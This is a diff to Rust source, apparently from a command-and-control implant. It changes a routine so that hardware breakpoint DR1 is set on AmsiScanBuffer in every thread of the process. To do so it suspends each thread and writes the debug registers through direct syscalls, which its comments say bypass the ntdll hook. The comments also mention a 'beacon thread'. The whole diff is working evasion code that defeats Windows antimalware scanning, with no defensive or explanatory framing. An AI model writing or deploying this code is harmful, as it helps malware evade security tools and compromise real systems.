@@ -289,30 +289,96 @@ unsafe fn rearm_dr1() -> windows::core::Result<()> {
     dbg_log(&format!("rearm: AmsiScanBuffer={:#x}", amsi_addr));
     AMSI_ADDR = amsi_addr;
 
-    #[repr(C, align(16))]
-    struct Ctx([u8; CTX_SIZE]);
-    let mut ctx = Ctx([0u8; CTX_SIZE]);
-    let p = ctx.0.as_mut_ptr();
-    *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
+    arm_all_threads(amsi_addr);
+    Ok(())
+}
 
-    // Read current debug registers via direct syscall (bypasses ntdll hook).
-    let get_ret = nt_get_context_thread_syscall(CURRENT_THREAD, p);
-    dbg_log(&format!("rearm: NtGetContextThread syscall ret={}", get_ret));
-    if get_ret < 0 {
-        return Ok(());
+// ── Arm DR1 on every thread in this process ─────────────────────────────────
+//
+// Hardware breakpoints are per-thread. The CLR's AMSI integration calls
+// AmsiScanBuffer on a ThreadPool/managed worker thread, not the beacon
+// thread that triggered rearm. We must set DR1 on ALL threads in the
+// process, including ones we haven't seen yet, so the BP fires no matter
+// which thread the scan happens on.
+//
+// We use SuspendThread → NtGetContextThread → set DR1 → NtSetContextThread
+// → ResumeThread per thread (direct syscalls for the context ops). The
+// current thread is armed without suspend (suspending self deadlocks).
+
+unsafe fn arm_all_threads(amsi_addr: u64) {
+    use windows::Win32::System::Diagnostics::ToolHelp::{
+        CreateToolhelp32Snapshot, Thread32First, Thread32Next,
+        TH32CS_SNAPTHREAD, THREADENTRY32,
+    };
+    use windows::Win32::System::Threading::{
+        OpenThread, SuspendThread, ResumeThread,
+        GetCurrentProcessId, GetCurrentThreadId,
+        THREAD_SUSPEND_RESUME, THREAD_GET_CONTEXT, THREAD_SET_CONTEXT,
+    };
+
+    let pid = GetCurrentProcessId();
+    let cur_tid = GetCurrentThreadId();
+
+    let snap = match CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0) {
+        Ok(s) => s,
+        Err(_) => { dbg_log("arm: snapshot failed"); return; }
+    };
+
+    let mut te: THREADENTRY32 = std::mem::zeroed();
+    te.dwSize = std::mem::size_of::<THREADENTRY32>() as u32;
+
+    if Thread32First(snap, &mut te).is_err() {
+        dbg_log("arm: Thread32First failed");
+        let _ = CloseHandle(snap);
+        return;
     }
 
-    let cur_dr1 = *(p.add(OFF_DR1) as *const u64);
-    dbg_log(&format!("rearm: current DR1={:#x}", cur_dr1));
-    if cur_dr1 == amsi_addr { dbg_log("rearm: DR1 already set — skipping"); return Ok(()); }
+    let access = THREAD_SUSPEND_RESUME | THREAD_GET_CONTEXT | THREAD_SET_CONTEXT;
+    let mut armed = 0i32;
+    let mut skipped = 0i32;
 
-    *(p.add(OFF_DR1) as *mut u64) = amsi_addr;
-    let dr7 = *(p.add(OFF_DR7) as *const u64);
-    *(p.add(OFF_DR7) as *mut u64) = (dr7 & !0x00F0_000C) | 0x0000_0004;
+    loop {
+        if te.th32OwnerProcessID == pid {
+            let tid = te.th32ThreadID;
+            let is_current = tid == cur_tid;
+            if let Ok(h) = OpenThread(access, false, tid) {
+                let handle = h.0 as usize;
 
-    // Write via direct syscall (bypasses ntdll hook).
-    let set_ret = nt_set_context_thread_syscall(CURRENT_THREAD, p);
-    dbg_log(&format!("rearm: NtSetContextThread syscall ret={} DR1={:#x} DR7={:#x}",
-        set_ret, amsi_addr, (dr7 & !0x00F0_000C) | 0x0000_0004));
-    Ok(())
+                #[repr(C, align(16))]
+                struct Ctx([u8; CTX_SIZE]);
+                let mut ctx = Ctx([0u8; CTX_SIZE]);
+                let p = ctx.0.as_mut_ptr();
+                *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
+
+                // Suspend other threads before touching their context.
+                let mut did_suspend = false;
+                if !is_current {
+                    if let Ok(_prev) = SuspendThread(h) { did_suspend = true; }
+                }
+
+                let get_ret = nt_get_context_thread_syscall(handle, p);
+                let cur_dr1 = *(p.add(OFF_DR1) as *const u64);
+
+                if get_ret < 0 {
+                    dbg_log(&format!("arm tid={}: getctx ret={}", tid, get_ret));
+                } else if cur_dr1 == amsi_addr {
+                    skipped += 1;
+                } else {
+                    *(p.add(OFF_DR1) as *mut u64) = amsi_addr;
+                    let dr7 = *(p.add(OFF_DR7) as *const u64);
+                    *(p.add(OFF_DR7) as *mut u64) = (dr7 & !0x00F0_000C) | 0x0000_0004;
+                    let set_ret = nt_set_context_thread_syscall(handle, p);
+                    if set_ret >= 0 { armed += 1; }
+                    else { dbg_log(&format!("arm tid={}: setctx ret={}", tid, set_ret)); }
+                }
+
+                if did_suspend { ResumeThread(h); }
+                let _ = CloseHandle(h);
+            }
+        }
+        if Thread32Next(snap, &mut te).is_err() { break; }
+    }
+
+    let _ = CloseHandle(snap);
+    dbg_log(&format!("arm: armed={} skipped={} cur_tid={}", armed, skipped, cur_tid));
 }
